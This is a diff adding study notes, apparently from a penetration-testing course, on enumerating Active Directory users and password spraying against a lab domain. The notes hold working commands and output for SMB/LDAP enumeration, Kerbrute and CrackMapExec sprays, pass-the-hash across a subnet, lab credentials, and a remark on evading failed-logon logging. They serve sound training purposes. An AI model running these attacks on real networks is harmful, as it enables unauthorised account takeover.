@@ -571,3 +571,185 @@ rpcclient -U "" -N 172.16.5.5
 rpcclient $> getdompwinfo
 ```
 # Password Spraying - Making a Target User List
+## Detailed User Enumeration
+
+To mount a successful password spraying attack, we first need a list of valid domain users to attempt to authenticate with. There are several ways that we can gather a target list of valid users:
+
+- By leveraging an SMB NULL session to retrieve a complete list of domain users from the domain controller
+- Utilizing an LDAP anonymous bind to query LDAP anonymously and pull down the domain user list
+- Using a tool such as `Kerbrute` to validate users utilizing a word list from a source such as the [statistically-likely-usernames](https://github.com/insidetrust/statistically-likely-usernames) GitHub repo, or gathered by using a tool such as [linkedin2username](https://github.com/initstring/linkedin2username) to create a list of potentially valid users
+- Using a set of credentials from a Linux or Windows attack system either provided by our client or obtained through another means such as LLMNR/NBT-NS response poisoning using `Responder` or even a successful password spray using a smaller wordlist
+
+No matter the method we choose, it is also vital for us to consider the domain password policy. If we have an SMB NULL session, LDAP anonymous bind, or a set of valid credentials, we can enumerate the password policy. Having this policy in hand is very useful because the minimum password length and whether or not password complexity is enabled can help us formulate the list of passwords we will try in our spray attempts. Knowing the account lockout threshold and bad password timer will tell us how many spray attempts we can do at a time without locking out any accounts and how many minutes we should wait between spray attempts.
+
+Always keep a log of our activities, including, but not limited to:
+
+- The accounts targeted
+- Domain Controller used in the attack
+- Time of the spray
+- Date of the spray
+- Password(s) attempted
+## SMB NULL Session to Pull User List
+
+Some tools that can leverage SMB NULL sessions and LDAP anonymous binds include [enum4linux](https://github.com/portcullislabs/enum4linux), [rpcclient](https://www.samba.org/samba/docs/current/man-html/rpcclient.1.html), and [CrackMapExec](https://github.com/byt3bl33d3r/CrackMapExec), among others. Regardless of the tool, we'll have to do a bit of filtering to clean up the output and obtain a list of only usernames, one on each line. We can do this with `enum4linux` with the `-U` flag.
+
+```shell
+enum4linux -U 172.16.5.5 | grep "user:" | cut -f2 -d"[" | cut -f1 -d"]"
+```
+#### Using rpcclient
+
+We can use the `enumdomusers` command after connecting anonymously using `rpcclient`.
+
+```shell
+rpcclient -U "" -N 172.16.5.5 
+
+rpcclient $> enumdomusers
+```
+#### Using CrackMapExec --users Flag
+
+Finally, we can use `CrackMapExec` with the `--users` flag. This is a useful tool that will also show the `badpwdcount` (invalid login attempts), so we can remove any accounts from our list that are close to the lockout threshold. It also shows the `baddpwdtime`, which is the date and time of the last bad password attempt, so we can see how close an account is to having its `badpwdcount` reset. In an environment with multiple Domain Controllers, this value is maintained separately on each one. To get an accurate total of the account's bad password attempts, we would have to either query each Domain Controller and use the sum of the values or query the Domain Controller with the PDC Emulator FSMO role.
+#### Using CrackMapExec --users Flag
+
+```shell
+crackmapexec smb 172.16.5.5 --users
+```
+## Gathering Users with LDAP Anonymous
+
+We can use various tools to gather users when we find an LDAP anonymous bind. Some examples include [windapsearch](https://github.com/ropnop/windapsearch) and [ldapsearch](https://linux.die.net/man/1/ldapsearch). If we choose to use `ldapsearch` we will need to specify a valid LDAP search filter. We can learn more about these search filters in the [Active Directory LDAP](https://academy.hackthebox.com/course/preview/active-directory-ldap) module.
+#### Using ldapsearch
+
+```shell
+ldapsearch -h 172.16.5.5 -x -b "DC=INLANEFREIGHT,DC=LOCAL" -s sub "(&(objectclass=user))" | grep sAMAccountName: | cut -f2 -d" "
+```
+#### Using windapsearch
+
+Tools such as `windapsearch` make this easier (though we should still understand how to create our own LDAP search filters). Here we can specify anonymous access by providing a blank username with the `-u` flag and the `-U` flag to tell the tool to retrieve just users.
+
+```shell
+./windapsearch.py --dc-ip 172.16.5.5 -u "" -U
+```
+## Enumerating Users with Kerbrute
+
+As mentioned in the `Initial Enumeration of The Domain` section, if we have no access at all from our position in the internal network, we can use `Kerbrute` to enumerate valid AD accounts and for password spraying.
+
+This tool uses [Kerberos Pre-Authentication](https://ldapwiki.com/wiki/Wiki.jsp?page=Kerberos%20Pre-Authentication), which is a much faster and potentially stealthier way to perform password spraying. This method does not generate Windows event ID [4625: An account failed to log on](https://docs.microsoft.com/en-us/windows/security/threat-protection/auditing/event-4625), or a logon failure which is often monitored for.
+#### Kerbrute User Enumeration
+
+```shell
+kerbrute userenum -d inlanefreight.local --dc 172.16.5.5 /opt/jsmith.txt
+```
+
+We've checked over 48,000 usernames in just over 12 seconds and discovered 50+ valid ones. Using Kerbrute for username enumeration will generate event ID [4768: A Kerberos authentication ticket (TGT) was requested](https://docs.microsoft.com/en-us/windows/security/threat-protection/auditing/event-4768).
+## Credentialed Enumeration to Build our User List
+
+With valid credentials, we can use any of the tools stated previously to build a user list. A quick and easy way is using CrackMapExec.
+#### Using CrackMapExec with Valid Credentials
+
+```shell
+sudo crackmapexec smb 172.16.5.5 -u htb-student -p Academy_student_AD! --users
+```
+## Exercise
+
+```shell
+rpcclient -U "" -N 172.16.5.5 # Valid no pass no user account
+# We got inlanefreight.local with a nmap
+sudo nmap 172.16.5.5 -Pn -sV -v
+Starting Nmap 7.92 ( https://nmap.org ) at 2026-12-16 00:25 EST
+NSE: Loaded 45 scripts for scanning.
+Initiating ARP Ping Scan at 00:25
+Scanning 172.16.5.5 [1 port]
+Completed ARP Ping Scan at 00:25, 0.06s elapsed (1 total hosts)
+Initiating SYN Stealth Scan at 00:25
+Scanning inlanefreight.local (172.16.5.5) [1000 ports]
+Discovered open port 3389/tcp on 172.16.5.5
+Discovered open port 53/tcp on 172.16.5.5
+Discovered open port 135/tcp on 172.16.5.5
+Discovered open port 139/tcp on 172.16.5.5
+Discovered open port 445/tcp on 172.16.5.5
+Discovered open port 88/tcp on 172.16.5.5
+Discovered open port 464/tcp on 172.16.5.5
+Discovered open port 593/tcp on 172.16.5.5
+Discovered open port 3269/tcp on 172.16.5.5
+Discovered open port 636/tcp on 172.16.5.5
+Discovered open port 389/tcp on 172.16.5.5
+Discovered open port 3268/tcp on 172.16.5.5
+---
+kerbrute userenum -d inlanefreight.local --dc 172.16.5.5 /opt/jsmith.txt
+----
+026/12/16 00:28:10 >  [+] VALID USERNAME:	 jshay@inlanefreight.local
+2026/12/16 00:28:11 >  [+] VALID USERNAME:	 jhermann@inlanefreight.local
+2026/12/16 00:28:12 >  [+] VALID USERNAME:	 whouse@inlanefreight.local
+2026/12/16 00:28:12 >  [+] VALID USERNAME:	 emercer@inlanefreight.local
+2026/12/16 00:28:13 >  [+] VALID USERNAME:	 wshepherd@inlanefreight.local
+2026/12/16 00:28:14 >  Done! Tested 48705 usernames (56 valid) in 10.023 seconds
+```
+# Internal Password Spraying - from Linux
+
+Now that we have created a wordlist using one of the methods outlined in the previous sections, it’s time to execute our attack. The following sections will let us practice Password Spraying from Linux and Windows hosts. This is a key focus for us as it is one of two main avenues for gaining domain credentials for access, but one that we also must proceed with cautiously.
+## Internal Password Spraying from a Linux Host
+
+Once we’ve created a wordlist using one of the methods shown in the previous section, it’s time to execute the attack.
+#### Using a Bash one-liner for the Attack
+
+```shell
+for u in $(cat valid_users.txt);do rpcclient -U "$u%Welcome1" -c "getusername;quit" 172.16.5.5 | grep Authority; done
+```
+
+Let's try this out against the target environment.
+
+```shell
+for u in $(cat valid_users.txt);do rpcclient -U "$u%Welcome1" -c "getusername;quit" 172.16.5.5 | grep Authority; done 
+
+Account Name: tjohnson, Authority Name: INLANEFREIGHT 
+Account Name: sgage, Authority Name: INLANEFREIGHT
+```
+
+We can also use `Kerbrute` for the same attack as discussed previously.
+#### Using Kerbrute for the Attack
+
+```shell
+kerbrute passwordspray -d inlanefreight.local --dc 172.16.5.5 valid_users.txt Welcome1
+```
+
+There are multiple other methods for performing password spraying from Linux. Another great option is using `CrackMapExec`
+#### Using CrackMapExec & Filtering Logon Failures
+
+```shell
+sudo crackmapexec smb 172.16.5.5 -u valid_users.txt -p Password123 | grep + SMB 172.16.5.5 445 ACADEMY-EA-DC01 [+] INLANEFREIGHT.LOCAL\avazquez:Password123
+```
+
+After getting one (or more!) hits with our password spraying attack, we can then use `CrackMapExec` to validate the credentials quickly against a Domain Controller.
+#### Validating the Credentials with CrackMapExec
+
+```shell
+sudo crackmapexec smb 172.16.5.5 -u avazquez -p Password123
+```
+## Local Administrator Password Reuse
+
+Internal password spraying is not only possible with domain user accounts. If you obtain administrative access and the NTLM password hash or cleartext password for the local administrator account (or another privileged local account), this can be attempted across multiple hosts in the network. Local administrator account password reuse is widespread due to the use of gold images in automated deployments and the perceived ease of management by enforcing the same password across multiple hosts.
+
+CrackMapExec is a handy tool for attempting this attack. It is worth targeting high-value hosts such as `SQL` or `Microsoft Exchange` servers, as they are more likely to have a highly privileged user logged in or have their credentials persistent in memory.
+
+Sometimes we may only retrieve the NTLM hash for the local administrator account from the local SAM database. In these instances, we can spray the NT hash across an entire subnet (or multiple subnets) to hunt for local administrator accounts with the same password set. In the example below, we attempt to authenticate to all hosts in a /23 network using the built-in local administrator account NT hash retrieved from another machine. The `--local-auth` flag will tell the tool only to attempt to log in one time on each machine which removes any risk of account lockout. `Make sure this flag is set so we don't potentially lock out the built-in administrator for the domain`. By default, without the local auth option set, the tool will attempt to authenticate using the current domain, which could quickly result in account lockouts.
+
+>[!Important]
+>`--local-auth` no es solo una opción de conveniencia: es el **candado de seguridad** que impide que un spray masivo de hash contra cientos de hosts termine, por accidente, bloqueando la cuenta de Administrador del dominio completo — justo lo que advierte la frase que remarcaste en tu texto.
+#### Local Admin Spraying with CrackMapExec
+
+```shell
+sudo crackmapexec smb --local-auth 172.16.5.0/23 -u administrator -H 88ad09182de639ccc6579eb0849751cf | grep +
+```
+
+The output above shows that the credentials were valid as a local admin on `3` systems in the `172.16.5.0/23` subnet. We could then move to enumerate each system to see if we can find anything that will help further our access.
+
+One way to remediate this issue is using the free Microsoft tool [Local Administrator Password Solution (LAPS)](https://www.microsoft.com/en-us/download/details.aspx?id=46899) to have Active Directory manage local administrator passwords and enforce a unique password on each host that rotates on a set interval.
+## Exercise
+### Find the user account starting with the letter "s" that has the password Welcome1. Submit the username as your answer.
+
+```shell
+grep -i "^s" /opt/jsmith.txt > Susers.txt # Filtra users que mepiecen con s o S
+```
+
+```shell
+kerbrute passwordspray -d inlanefreight.local --dc 172.16.5.5  Susers.txt "Welcome1"
+```
